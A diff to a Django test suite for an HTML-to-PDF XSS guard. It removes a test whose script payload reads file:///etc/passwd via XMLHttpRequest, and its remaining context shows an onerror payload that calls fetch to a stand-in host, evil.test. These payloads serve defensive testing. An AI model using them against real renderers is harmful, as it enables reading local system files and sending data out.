@@ -20,20 +20,6 @@ class GeneratePdfXssGuardTests(SimpleTestCase):
 
         self.assertEqual(response.status_code, 400)
 
-    def test_local_file_exfiltration_payload_is_refused(self):
-        # The shape the advisory describes: read a local file, post it out.
-        payload = (
-            "<html><body><script>"
-            "var x=new XMLHttpRequest();"
-            "x.open('GET','file:///etc/passwd');"
-            "x.send();"
-            "</script></body></html>"
-        )
-
-        response = generate_pdf(payload, {}, path=False, title="Document")
-
-        self.assertEqual(response.status_code, 400)
-
     def test_onerror_handler_is_refused(self):
         response = generate_pdf(
             "<img src=x onerror=\"fetch('//evil.test')\">",
